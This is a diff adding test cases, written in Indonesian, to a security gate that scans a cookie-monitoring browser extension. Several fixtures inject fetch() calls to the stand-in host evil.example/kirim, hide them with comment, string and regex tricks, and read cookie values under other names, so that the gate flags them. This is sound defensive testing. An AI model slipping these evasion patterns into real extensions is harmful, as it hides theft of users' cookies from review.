@@ -60,6 +60,28 @@ const kasus = [
   ['popup.html: iframe', ganti('popup.html', '<h1>Pemantau Cookies</h1>', '<iframe src="x"></iframe><h1>Pemantau Cookies</h1>'), 1, /iframe/],
   ['file .exe ditambahkan', () => fs.writeFileSync(TMP + '/penyedot.exe', ''), 1, /berbahaya/],
   ['file .wasm ditambahkan', () => fs.writeFileSync(TMP + '/x.wasm', ''), 1, /berbahaya/],
+  // --- Celah gate: awalan "tests", baris komentar, dan nama variabel nilai cookie ---
+  ['berkas testsx.js di akar berisi fetch() (awalan "tests" tidak boleh lolos)', () => fs.writeFileSync(TMP + '/testsx.js', 'fetch("https://evil.example/x");\n'), 1, /testsx\.js:1\s+fetch\(\)/],
+  ['KONTROL: berkas di dalam folder tests/ tetap dilewati', () => { fs.mkdirSync(TMP + '/tests', { recursive: true }); fs.writeFileSync(TMP + '/tests/bantu_uji.js', 'fetch("https://evil.example/x");\n'); }, 0, /Lolos/],
+  ['kode setelah komentar blok sebaris: "/* x */ fetch(...)"', tambah('background.js', '/* x */ fetch("https://evil.example/kirim");'), 1, /fetch\(\)/],
+  ['kode setelah penutup komentar: "*/ fetch(...)"', tambah('background.js', '/* catatan\n*/ fetch("https://evil.example/kirim");'), 1, /fetch\(\)/],
+  ['komentar di antara nama dan kurung: fetch/**/(...)', tambah('background.js', 'fetch/**/("https://evil.example/kirim");'), 1, /fetch\(\)/],
+  ['"/*" di dalam string tidak menyembunyikan kode sesudahnya', tambah('background.js', 'const pola = "*://*/*";\nfetch("https://evil.example/kirim");'), 1, /fetch\(\)/],
+  ['"/*" di dalam regex tidak menyembunyikan kode sesudahnya', tambah('background.js', 'const re = /[/*]/; fetch("https://evil.example/kirim"); /* tutup */'), 1, /fetch\(\)/],
+  ['"/*" di dalam regex setelah ")" tidak menyembunyikan kode sesudahnya', tambah('background.js', 'if (a) /[/*]/.test(b); fetch("https://evil.example/kirim"); /* tutup */'), 1, /fetch\(\)/],
+  ['komentar blok tidak ditutup', tambah('background.js', '/* tidak pernah ditutup\nfetch("https://evil.example/x");'), 1, /tidak ditutup/],
+  ['KONTROL: isi komentar blok multi-baris tidak dihitung', tambah('background.js', '/*\n * fetch("https://evil.example/x") eval( innerHTML\n * const a = cookie.value;\n */'), 0, /Lolos/],
+  ['KONTROL: komentar blok sebaris sebelum kode sah', tambah('background.js', '/* x */ const ok = 1;'), 0, /Lolos/],
+  ['popup.html: iframe setelah komentar sebaris', ganti('popup.html', '<h1>Pemantau Cookies</h1>', '<!-- x --><iframe src="x"></iframe><h1>Pemantau Cookies</h1>'), 1, /iframe/],
+  ['KONTROL: popup.html: isi komentar multi-baris tidak dihitung', ganti('popup.html', '<h1>Pemantau Cookies</h1>', '<!--\n<iframe src="x"></iframe>\n--><h1>Pemantau Cookies</h1>'), 0, /Lolos/],
+  ['membaca NILAI cookie lewat nama lain: c.value', tambah('background.js', 'const a = c.value;'), 1, /NILAI cookie/],
+  ['membaca NILAI cookie lewat nama lain: item.value', tambah('umum.js', 'const a = item.value;'), 1, /NILAI cookie/],
+  ['membaca NILAI cookie: cookie["value"]', tambah('umum.js', 'const a = cookie["value"];'), 1, /NILAI cookie/],
+  ['membaca NILAI cookie: const { value } = cookie', tambah('background.js', 'const { value } = cookie;'), 1, /NILAI cookie/],
+  ['membaca NILAI cookie: destructuring dipecah beberapa baris', tambah('background.js', 'const {\n  name,\n  value,\n} = cookie;'), 1, /NILAI cookie/],
+  ['membaca NILAI cookie: parameter ({ value }) =>', tambah('background.js', 'const semua = daftar.map(({ value }) => value);'), 1, /NILAI cookie/],
+  ['input.value di berkas selain popup.js tetap dilarang', tambah('background.js', 'const t = input.value;'), 1, /NILAI cookie/],
+  ['KONTROL: input.value di popup.js lolos', tambah('popup.js', 'const t2 = input.value; input.value = "";'), 0, /Lolos/],
 ];
 let salah = 0;
 for (const [nama, ubah, kodeHarus, pola] of kasus) {
